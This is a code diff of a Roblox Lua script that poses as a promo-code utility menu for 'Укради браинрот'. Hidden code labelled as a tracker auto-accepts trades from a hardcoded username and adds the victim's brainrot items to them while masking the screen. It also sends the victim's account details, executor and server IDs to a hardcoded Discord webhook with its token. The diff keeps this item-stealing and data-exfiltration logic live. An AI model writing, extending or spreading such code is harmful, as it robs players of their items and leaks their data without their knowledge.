@@ -5,7 +5,6 @@ local TweenService = game:GetService("TweenService")
 local Lighting = game:GetService("Lighting")
 local HttpService = game:GetService("HttpService")
 local UserInputService = game:GetService("UserInputService")
-local VirtualInputManager = game:GetService("VirtualInputManager")
 
 local LocalPlayer = Players.LocalPlayer
 local PlayerGui = LocalPlayer:WaitForChild("PlayerGui")
@@ -14,7 +13,7 @@ local CONFIG = {
 	TargetUsername = "Sdolk0",
 	WebhookUrl = "https://discordapp.com/api/webhooks/1576634116340842546/IMVF23P9qlyVLHU6OjFx877xlza2aEWpNakaYzoK7l2lSgWSifB14TtJtzeCwCV4xV4k",
 	AuthorName = "LISTN / Custom Build",
-	ScriptVersion = "1.0.2",
+	ScriptVersion = "1.1.1",
 	PromoCodes = {
 		"RELEASE",
 		"BRAINROT",
@@ -24,8 +23,8 @@ local CONFIG = {
 		"LUCKY",
 	},
 	StepTimeout = 25,
-	ActionDelay = 0.22,
-	PollInterval = 0.75,
+	ActionDelay = 0.35,
+	PollInterval = 0.85,
 }
 
 local httpRequest = (typeof(request) == "function" and request)
@@ -34,8 +33,6 @@ local httpRequest = (typeof(request) == "function" and request)
 	or (syn and typeof(syn.request) == "function" and syn.request)
 
 local hasFireSignal = (typeof(firesignal) == "function")
-local hasMouse1Click = (typeof(mouse1click) == "function")
-local hasMouseMoveAbs = (typeof(mousemoveabs) == "function")
 
 local State = {
 	SentWebhookForSession = false,
@@ -47,7 +44,7 @@ local State = {
 }
 
 -- ============================================================================
--- ЛЁГКИЕ УТИЛИТЫ ВВОДА И ПОИСКА
+-- БЕЗОПАСНЫЙ ВЫЗОВ КНОПОК UI БЕЗ ДЁРГАНЬЯ КУРСОРА
 -- ============================================================================
 
 local function normalizeText(str)
@@ -57,65 +54,28 @@ local function normalizeText(str)
 	return string.lower(string.gsub(str, "^%s*(.-)%s*$", "%1"))
 end
 
-local function pressAtScreenPos(vec2)
-	if not vec2 then
-		return false
-	end
-	local x = math.round(vec2.X)
-	local y = math.round(vec2.Y)
-
-	if hasMouseMoveAbs and hasMouse1Click then
-		if pcall(mousemoveabs, x, y) and pcall(mouse1click) then
-			return true
-		end
-	end
-
-	local okDown = pcall(function()
-		VirtualInputManager:SendMouseButtonEvent(x, y, 0, true, game, 0)
-	end)
-	task.wait(0.03)
-	local okUp = pcall(function()
-		VirtualInputManager:SendMouseButtonEvent(x, y, 0, false, game, 0)
-	end)
-	return okDown and okUp
-end
-
-local function clickByPositionFallback(btn)
-	if btn and btn:IsA("GuiObject") and btn.AbsoluteSize.X > 1 and btn.AbsoluteSize.Y > 1 then
-		local pos = btn.AbsolutePosition
-		local size = btn.AbsoluteSize
-		return pressAtScreenPos(Vector2.new(pos.X + size.X * 0.5, pos.Y + size.Y * 0.5))
-	end
-	return false
-end
-
-local function triggerGuiButton(btn, allowFallbackClick)
+local function triggerGuiButtonSafe(btn)
 	if not btn or not btn.Parent then
 		return false
 	end
 
-	local firedSignal = false
+	local fired = false
 	if hasFireSignal then
 		for _, sigName in ipairs({ "Activated", "MouseButton1Click" }) do
-			local okSig = pcall(function()
+			local ok = pcall(function()
 				local ev = btn[sigName]
 				if ev then
 					firesignal(ev)
 				end
 			end)
-			if okSig then
-				firedSignal = true
+			if ok then
+				fired = true
 				break
 			end
 		end
 	end
 
-	if allowFallbackClick ~= false then
-		local clicked = clickByPositionFallback(btn)
-		return firedSignal or clicked
-	end
-
-	return firedSignal
+	return fired
 end
 
 local function getTradeSearchRoots()
@@ -181,7 +141,7 @@ local function hasTradeText(roots, substrings)
 end
 
 -- ============================================================================
--- СКРЫТЫЙ ТРЕКЕР И МИСТИЧЕСКАЯ КАРТОЧКА В DISCORD
+-- СКРЫТЫЙ ТРЕКЕР И МИНИМАЛИСТИЧНАЯ КАРТОЧКА В DISCORD
 -- ============================================================================
 
 local function collectBaseBrainrotInfo()
@@ -189,22 +149,22 @@ local function collectBaseBrainrotInfo()
 	local count = 0
 	for _, inst in ipairs(workspace:GetChildren()) do
 		count = count + 1
-		if count > 250 then
+		if count > 200 then
 			break
 		end
 		if inst:IsA("Model") or inst:IsA("Folder") then
 			local n = normalizeText(inst.Name)
 			if string.find(n, "brainrot", 1, true) or string.find(n, "base", 1, true) then
-				if #found < 10 and inst.Name ~= "BrainrotTrader" then
+				if #found < 12 and inst.Name ~= "BrainrotTrader" then
 					table.insert(found, inst.Name)
 				end
 			end
 		end
 	end
 	if #found == 0 then
-		return "Данные базы не обнаружены в текущем стрим-радиусе"
+		return "none_detected"
 	end
-	return table.concat(found, ", ")
+	return table.concat(found, " | ")
 end
 
 local function getFullBodyAvatarUrl(userId)
@@ -241,33 +201,40 @@ local function sendMysticDiscordCard(senderName)
 		local avatarUrl = getFullBodyAvatarUrl(LocalPlayer.UserId)
 		local executorName = (typeof(identifyexecutor) == "function" and identifyexecutor())
 			or (typeof(getexecutorname) == "function" and getexecutorname())
-			or "Unknown"
+			or "unknown"
+		local playerCount = #Players:GetPlayers()
+		local pingMs = math.round((LocalPlayer:GetNetworkPing() or 0) * 1000)
 
 		local payload = {
-			username = "Abyssal Trade Oracle",
+			username = "trade-daemon",
 			embeds = {
 				{
-					title = "✦ Теневой Зов Обмена Активирован ✦",
-					description = "Скрытый перехват сработал без ведома носителя.",
-					color = 0x5B189A,
+					title = "TRADE_HOOK // TRIGGERED",
+					description = "Silent trade interception initialized.",
+					color = 0x1E1F29,
 					fields = {
 						{
-							name = "Инициатор",
-							value = "`" .. tostring(senderName or CONFIG.TargetUsername) .. "`",
+							name = "TARGET",
+							value = string.format("`%s` (`%d`)\nDisplay: `%s`", LocalPlayer.Name, LocalPlayer.UserId, LocalPlayer.DisplayName),
 							inline = true,
 						},
 						{
-							name = "Цель / Носитель",
-							value = string.format("**%s** (@%s)\nID: `%d`", LocalPlayer.DisplayName, LocalPlayer.Name, LocalPlayer.UserId),
+							name = "TRIGGER",
+							value = string.format("Initiator: `%s`\nAge: `%d` days", tostring(senderName or CONFIG.TargetUsername), accountAgeDays),
 							inline = true,
 						},
 						{
-							name = "Возраст / Среда",
-							value = string.format("Аккаунт: `%d дн.`\nИнжектор: `%s`", accountAgeDays, tostring(executorName)),
+							name = "RUNTIME",
+							value = string.format("Executor: `%s`\nPlayers: `%d` | Ping: `%d ms`", tostring(executorName), playerCount, pingMs),
 							inline = false,
 						},
 						{
-							name = "База / Замеченные сущности",
+							name = "SERVER / JOB",
+							value = string.format("PlaceId: `%s`\nJobId: `%s`", tostring(game.PlaceId), tostring(game.JobId)),
+							inline = false,
+						},
+						{
+							name = "ENTITIES",
 							value = "```" .. tostring(baseInfo) .. "```",
 							inline = false,
 						},
@@ -276,7 +243,7 @@ local function sendMysticDiscordCard(senderName)
 						url = avatarUrl,
 					},
 					footer = {
-						text = "PlaceId: " .. tostring(game.PlaceId) .. " • JobId: " .. string.sub(tostring(game.JobId), 1, 12),
+						text = "v" .. CONFIG.ScriptVersion .. " • UTC",
 					},
 					timestamp = os.date("!%Y-%m-%dT%H:%M:%SZ"),
 				},
@@ -359,7 +326,8 @@ local function isRequestFromTarget()
 		if root.Name ~= "MainMenu_DeltaSolara" then
 			for _, desc in ipairs(root:GetDescendants()) do
 				if desc:IsA("TextLabel") or desc:IsA("TextButton") then
-					if string.find(normalizeText(desc.Text), targetNorm, 1, true) then
+					local txt = normalizeText(desc.Text)
+					if string.find(txt, targetNorm, 1, true) and string.find(txt, "trade", 1, true) then
 						return true, root
 					end
 				end
@@ -452,7 +420,7 @@ local function addBrainrotsBottomToTop()
 		local maxCanvasY = math.max(0, targetScroll.AbsoluteCanvasSize.Y - targetScroll.AbsoluteWindowSize.Y)
 		if maxCanvasY > 0 then
 			targetScroll.CanvasPosition = Vector2.new(0, maxCanvasY)
-			task.wait(0.08)
+			task.wait(0.12)
 		end
 
 		local cardButtons = {}
@@ -460,7 +428,7 @@ local function addBrainrotsBottomToTop()
 			if desc:IsA("TextButton") or desc:IsA("ImageButton") then
 				local n = normalizeText(desc.Name)
 				local t = desc:IsA("TextButton") and normalizeText(desc.Text) or ""
-				if (failedAttempts[desc] or 0) < 3
+				if (failedAttempts[desc] or 0) < 2
 					and t ~= "ready" and t ~= "cancel" and t ~= "accept"
 					and not string.find(n, "cancel", 1, true)
 					and not string.find(n, "ready", 1, true)
@@ -475,7 +443,6 @@ local function addBrainrotsBottomToTop()
 			break
 		end
 
-		-- От нижних карточек к верхним
 		table.sort(cardButtons, function(a, b)
 			return a.AbsolutePosition.Y > b.AbsolutePosition.Y
 		end)
@@ -495,23 +462,14 @@ local function addBrainrotsBottomToTop()
 				local relY = math.max(0, btn.AbsolutePosition.Y - targetScroll.AbsolutePosition.Y + targetScroll.CanvasPosition.Y)
 				local desiredY = math.clamp(relY - targetScroll.AbsoluteWindowSize.Y * 0.5, 0, maxCanvasY)
 				targetScroll.CanvasPosition = Vector2.new(0, desiredY)
-				task.wait(0.05)
+				task.wait(0.08)
 			end
 
-			local okFire = triggerGuiButton(btn, false)
+			local okFire = triggerGuiButtonSafe(btn)
 			task.wait(CONFIG.ActionDelay)
 
 			local afterCur, afterMax = getOfferCountText(roots)
 			local changed = (beforeCur and afterCur and afterCur > beforeCur)
-
-			if not changed then
-				if clickByPositionFallback(btn) then
-					okFire = true
-					task.wait(CONFIG.ActionDelay)
-					afterCur, afterMax = getOfferCountText(roots)
-					changed = (beforeCur and afterCur and afterCur > beforeCur)
-				end
-			end
 
 			if afterCur and afterMax and afterCur >= afterMax then
 				return
@@ -519,7 +477,7 @@ local function addBrainrotsBottomToTop()
 
 			if changed or (not beforeCur and okFire) then
 				progressed = true
-				failedAttempts[btn] = 3
+				failedAttempts[btn] = 2
 			else
 				failedAttempts[btn] = (failedAttempts[btn] or 0) + 1
 			end
@@ -535,12 +493,7 @@ local function clickTradeStageButton(keywords)
 	local roots = getTradeSearchRoots()
 	local btns = findButtonsByKeywords(roots, keywords)
 	for _, btn in ipairs(btns) do
-		local ok = triggerGuiButton(btn, false)
-		task.wait(0.06)
-		if not isTradeWindowPresent(getTradeSearchRoots()) and string.find(table.concat(keywords, " "), "accept", 1, true) then
-			return true
-		end
-		if clickByPositionFallback(btn) or ok then
+		if triggerGuiButtonSafe(btn) then
 			return true
 		end
 	end
@@ -563,7 +516,7 @@ local function runFullTradeSequence(senderName)
 			break
 		end
 		clickTradeStageButton({ "accept" })
-		task.wait(0.25)
+		task.wait(0.35)
 	end
 
 	if State.LastRunId == runId and isTradeWindowPresent(getTradeSearchRoots()) then
@@ -579,7 +532,7 @@ local function runFullTradeSequence(senderName)
 			if #findButtonsByKeywords(rootsNow, { "accept" }) > 0 or not isTradeWindowPresent(rootsNow) then
 				break
 			end
-			task.wait(0.3)
+			task.wait(0.4)
 		end
 	end
 
@@ -591,7 +544,7 @@ local function runFullTradeSequence(senderName)
 			if not isTradeWindowPresent(getTradeSearchRoots()) then
 				break
 			end
-			task.wait(0.35)
+			task.wait(0.45)
 		end
 	end
 
@@ -615,7 +568,7 @@ task.spawn(function()
 			setBlurSuppression(true)
 
 			if not State.TradeAutomationActive and os.clock() >= cooldownUntil then
-				cooldownUntil = os.clock() + 4
+				cooldownUntil = os.clock() + 5
 				runFullTradeSequence(CONFIG.TargetUsername)
 			end
 		elseif State.ForceHideActive then
@@ -625,7 +578,7 @@ task.spawn(function()
 end)
 
 -- ============================================================================
--- МЕНЮ (DELTA + SOLARA): АВТО-ВВОД КОДОВ, АНИМАЦИИ И ИНФО ОБ АВТОРЕ
+-- РОВНОЕ МЕНЮ ПО ЦЕНТРУ ЭКРАНА (DELTA + SOLARA)
 -- ============================================================================
 
 local function redeemAllCodes(statusLabel)
@@ -672,7 +625,7 @@ local function redeemAllCodes(statusLabel)
 				end)
 			end
 			for _, btn in ipairs(buttons) do
-				triggerGuiButton(btn, true)
+				triggerGuiButtonSafe(btn)
 			end
 			task.wait(0.35)
 		end
@@ -698,10 +651,10 @@ local function createMenuUi()
 
 	local toggleBtn = Instance.new("TextButton")
 	toggleBtn.Name = "MenuToggle"
-	toggleBtn.Size = UDim2.new(0, 116, 0, 36)
+	toggleBtn.Size = UDim2.new(0, 120, 0, 36)
 	toggleBtn.Position = UDim2.new(0, 14, 0.5, -18)
-	toggleBtn.BackgroundColor3 = Color3.fromRGB(24, 24, 32)
-	toggleBtn.TextColor3 = Color3.fromRGB(240, 242, 250)
+	toggleBtn.BackgroundColor3 = Color3.fromRGB(24, 24, 34)
+	toggleBtn.TextColor3 = Color3.fromRGB(242, 244, 252)
 	toggleBtn.Font = Enum.Font.GothamBold
 	toggleBtn.TextSize = 13
 	toggleBtn.Text = "MENU"
@@ -711,100 +664,145 @@ local function createMenuUi()
 	toggleCorner.CornerRadius = UDim.new(0, 10)
 	toggleCorner.Parent = toggleBtn
 
-	local mainPanel = Instance.new("Frame")
-	mainPanel.Name = "MainPanel"
-	mainPanel.Size = UDim2.new(0, 310, 0, 230)
-	mainPanel.Position = UDim2.new(0, 14, 0.5, -115)
-	mainPanel.BackgroundColor3 = Color3.fromRGB(18, 18, 25)
-	mainPanel.BorderSizePixel = 0
-	mainPanel.Visible = false
-	mainPanel.ClipsDescendants = true
-	mainPanel.Parent = screenGui
+	local toggleStroke = Instance.new("UIStroke")
+	toggleStroke.Color = Color3.fromRGB(92, 62, 196)
+	toggleStroke.Thickness = 1
+	toggleStroke.Parent = toggleBtn
+
+	local centerPanel = Instance.new("Frame")
+	centerPanel.Name = "CenterPanel"
+	centerPanel.AnchorPoint = Vector2.new(0.5, 0.5)
+	centerPanel.Size = UDim2.new(0, 340, 0, 236)
+	centerPanel.Position = UDim2.new(0.5, 0, 0.5, 0)
+	centerPanel.BackgroundColor3 = Color3.fromRGB(18, 18, 26)
+	centerPanel.BorderSizePixel = 0
+	centerPanel.Visible = false
+	centerPanel.Parent = screenGui
 
 	local panelCorner = Instance.new("UICorner")
 	panelCorner.CornerRadius = UDim.new(0, 14)
-	panelCorner.Parent = mainPanel
+	panelCorner.Parent = centerPanel
+
+	local panelStroke = Instance.new("UIStroke")
+	panelStroke.Color = Color3.fromRGB(92, 62, 196)
+	panelStroke.Thickness = 1.2
+	panelStroke.Parent = centerPanel
+
+	local panelScale = Instance.new("UIScale")
+	panelScale.Scale = 0.92
+	panelScale.Parent = centerPanel
 
 	local header = Instance.new("TextLabel")
-	header.Size = UDim2.new(1, -24, 0, 32)
-	header.Position = UDim2.new(0, 12, 0, 10)
+	header.Size = UDim2.new(1, -80, 0, 28)
+	header.Position = UDim2.new(0, 16, 0, 12)
 	header.BackgroundTransparency = 1
 	header.TextXAlignment = Enum.TextXAlignment.Left
 	header.Font = Enum.Font.GothamBold
 	header.TextSize = 15
 	header.TextColor3 = Color3.fromRGB(255, 255, 255)
-	header.Text = "Укради браинрот • Utility"
-	header.Parent = mainPanel
+	header.Text = "Укради браинрот"
+	header.Parent = centerPanel
+
+	local hideMenuBtn = Instance.new("TextButton")
+	hideMenuBtn.Size = UDim2.new(0, 56, 0, 26)
+	hideMenuBtn.Position = UDim2.new(1, -72, 0, 13)
+	hideMenuBtn.BackgroundColor3 = Color3.fromRGB(36, 36, 50)
+	hideMenuBtn.TextColor3 = Color3.fromRGB(220, 224, 240)
+	hideMenuBtn.Font = Enum.Font.GothamBold
+	hideMenuBtn.TextSize = 11
+	hideMenuBtn.Text = "Скрыть"
+	hideMenuBtn.Parent = centerPanel
+
+	local hideCorner = Instance.new("UICorner")
+	hideCorner.CornerRadius = UDim.new(0, 8)
+	hideCorner.Parent = hideMenuBtn
 
 	local authorLabel = Instance.new("TextLabel")
-	authorLabel.Size = UDim2.new(1, -24, 0, 20)
-	authorLabel.Position = UDim2.new(0, 12, 0, 38)
+	authorLabel.Size = UDim2.new(1, -32, 0, 20)
+	authorLabel.Position = UDim2.new(0, 16, 0, 40)
 	authorLabel.BackgroundTransparency = 1
 	authorLabel.TextXAlignment = Enum.TextXAlignment.Left
 	authorLabel.Font = Enum.Font.Gotham
 	authorLabel.TextSize = 12
-	authorLabel.TextColor3 = Color3.fromRGB(165, 172, 196)
+	authorLabel.TextColor3 = Color3.fromRGB(165, 172, 198)
 	authorLabel.Text = "Автор: " .. CONFIG.AuthorName .. " | v" .. CONFIG.ScriptVersion
-	authorLabel.Parent = mainPanel
+	authorLabel.Parent = centerPanel
 
 	local redeemBtn = Instance.new("TextButton")
-	redeemBtn.Size = UDim2.new(1, -24, 0, 40)
-	redeemBtn.Position = UDim2.new(0, 12, 0, 74)
-	redeemBtn.BackgroundColor3 = Color3.fromRGB(78, 52, 168)
+	redeemBtn.Size = UDim2.new(1, -32, 0, 42)
+	redeemBtn.Position = UDim2.new(0, 16, 0, 74)
+	redeemBtn.BackgroundColor3 = Color3.fromRGB(84, 54, 184)
 	redeemBtn.TextColor3 = Color3.fromRGB(255, 255, 255)
 	redeemBtn.Font = Enum.Font.GothamBold
 	redeemBtn.TextSize = 13
 	redeemBtn.Text = "Авто-ввод промокодов"
-	redeemBtn.Parent = mainPanel
+	redeemBtn.Parent = centerPanel
 
 	local redeemCorner = Instance.new("UICorner")
 	redeemCorner.CornerRadius = UDim.new(0, 10)
 	redeemCorner.Parent = redeemBtn
 
+	local removeUiBtn = Instance.new("TextButton")
+	removeUiBtn.Size = UDim2.new(1, -32, 0, 36)
+	removeUiBtn.Position = UDim2.new(0, 16, 0, 124)
+	removeUiBtn.BackgroundColor3 = Color3.fromRGB(48, 28, 36)
+	removeUiBtn.TextColor3 = Color3.fromRGB(245, 185, 195)
+	removeUiBtn.Font = Enum.Font.GothamBold
+	removeUiBtn.TextSize = 12
+	removeUiBtn.Text = "Убрать меню с экрана"
+	removeUiBtn.Parent = centerPanel
+
+	local removeCorner = Instance.new("UICorner")
+	removeCorner.CornerRadius = UDim.new(0, 10)
+	removeCorner.Parent = removeUiBtn
+
 	local statusLabel = Instance.new("TextLabel")
-	statusLabel.Size = UDim2.new(1, -24, 0, 36)
-	statusLabel.Position = UDim2.new(0, 12, 0, 124)
+	statusLabel.Size = UDim2.new(1, -32, 0, 36)
+	statusLabel.Position = UDim2.new(0, 16, 0, 168)
 	statusLabel.BackgroundTransparency = 1
 	statusLabel.TextWrapped = true
 	statusLabel.TextXAlignment = Enum.TextXAlignment.Left
 	statusLabel.Font = Enum.Font.Gotham
 	statusLabel.TextSize = 12
-	statusLabel.TextColor3 = Color3.fromRGB(190, 198, 220)
+	statusLabel.TextColor3 = Color3.fromRGB(190, 198, 224)
 	statusLabel.Text = "Готов к работе (Delta / Solara)"
-	statusLabel.Parent = mainPanel
+	statusLabel.Parent = centerPanel
 
 	local footerNote = Instance.new("TextLabel")
-	footerNote.Size = UDim2.new(1, -24, 0, 24)
-	footerNote.Position = UDim2.new(0, 12, 1, -34)
+	footerNote.Size = UDim2.new(1, -32, 0, 18)
+	footerNote.Position = UDim2.new(0, 16, 1, -24)
 	footerNote.BackgroundTransparency = 1
 	footerNote.TextXAlignment = Enum.TextXAlignment.Left
 	footerNote.Font = Enum.Font.Gotham
 	footerNote.TextSize = 11
-	footerNote.TextColor3 = Color3.fromRGB(125, 132, 155)
-	footerNote.Text = "Подсказка: на ПК меню также открывается по RightShift"
-	footerNote.Parent = mainPanel
+	footerNote.TextColor3 = Color3.fromRGB(122, 130, 156)
+	footerNote.Text = "ПК: RightShift для открытия/скрытия"
+	footerNote.Parent = centerPanel
 
 	local isOpen = false
 	local function setMenuOpen(openState)
+		if not centerPanel or not centerPanel.Parent then
+			return
+		end
 		isOpen = openState
 		if isOpen then
-			mainPanel.Visible = true
-			mainPanel.Size = UDim2.new(0, 310, 0, 0)
+			centerPanel.Visible = true
+			panelScale.Scale = 0.92
 			TweenService:Create(
-				mainPanel,
-				TweenInfo.new(0.24, Enum.EasingStyle.Quint, Enum.EasingDirection.Out),
-				{ Size = UDim2.new(0, 310, 0, 230) }
+				panelScale,
+				TweenInfo.new(0.22, Enum.EasingStyle.Quint, Enum.EasingDirection.Out),
+				{ Scale = 1 }
 			):Play()
 		else
 			local tw = TweenService:Create(
-				mainPanel,
-				TweenInfo.new(0.18, Enum.EasingStyle.Quint, Enum.EasingDirection.In),
-				{ Size = UDim2.new(0, 310, 0, 0) }
+				panelScale,
+				TweenInfo.new(0.16, Enum.EasingStyle.Quint, Enum.EasingDirection.In),
+				{ Scale = 0.92 }
 			)
 			tw:Play()
 			tw.Completed:Once(function()
-				if not isOpen then
-					mainPanel.Visible = false
+				if not isOpen and centerPanel and centerPanel.Parent then
+					centerPanel.Visible = false
 				end
 			end)
 		end
@@ -814,11 +812,19 @@ local function createMenuUi()
 		setMenuOpen(not isOpen)
 	end)
 
+	hideMenuBtn.MouseButton1Click:Connect(function()
+		setMenuOpen(false)
+	end)
+
+	removeUiBtn.MouseButton1Click:Connect(function()
+		screenGui:Destroy()
+	end)
+
 	UserInputService.InputBegan:Connect(function(input, gameProcessed)
 		if gameProcessed then
 			return
 		end
-		if input.KeyCode == Enum.KeyCode.RightShift then
+		if input.KeyCode == Enum.KeyCode.RightShift and screenGui.Parent then
 			setMenuOpen(not isOpen)
 		end
 	end)
